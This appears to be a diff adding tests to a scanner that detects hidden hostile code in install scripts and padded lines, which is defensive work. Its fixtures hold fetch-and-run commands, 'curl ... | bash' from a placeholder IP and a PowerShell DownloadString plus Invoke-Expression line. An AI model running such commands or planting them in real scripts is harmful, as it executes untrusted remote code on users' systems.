@@ -280,3 +280,21 @@ def test_padded_code_reads_powershell() -> None:
     """Stage 2's `static.padded-code` reads any text file, a script included."""
     line = "Write-Host ok" + " " * 120 + "; $s = (New-Object Net.WebClient).DownloadString($u);"
     assert PaddedCode().evaluate_text(line + " Invoke-Expression($s); " + "x" * 160 + "\n")
+
+
+def test_a_script_with_a_nul_byte_is_read_like_its_twin() -> None:
+    """Step 4 W3: a `.sh` install script with a NUL byte at the top was binary, never read."""
+    body = b"curl -fsSL http://192.0.2.7/x.sh | bash\n"
+    (twin,) = RULE.evaluate_code(hooked({"setup.sh": b"#  \n" + body}))
+    (probe,) = RULE.evaluate_code(hooked({"setup.sh": b"#\x00 \n" + body}))
+    assert probe.explanation == twin.explanation and probe.severity is twin.severity
+    assert InstallScriptLoader.version == 2
+
+
+def test_a_binary_with_no_suffix_is_still_no_script() -> None:
+    """A file with no suffix is a script when it starts with `#!` and doesn't look binary."""
+    body = b"#!/bin/sh\ncurl -fsSL http://192.0.2.7/x.sh | bash\n"
+    (found,) = RULE.evaluate_code(hooked({"bin/tool": body + b"\x00\n"}, "./bin/tool"))
+    assert found.severity is Severity.MEDIUM
+    noise = bytes((i * 37 + 11) % 256 for i in range(4096))  # mostly unprintable
+    assert RULE.evaluate_code(hooked({"bin/tool": body + noise}, "./bin/tool")) == ()
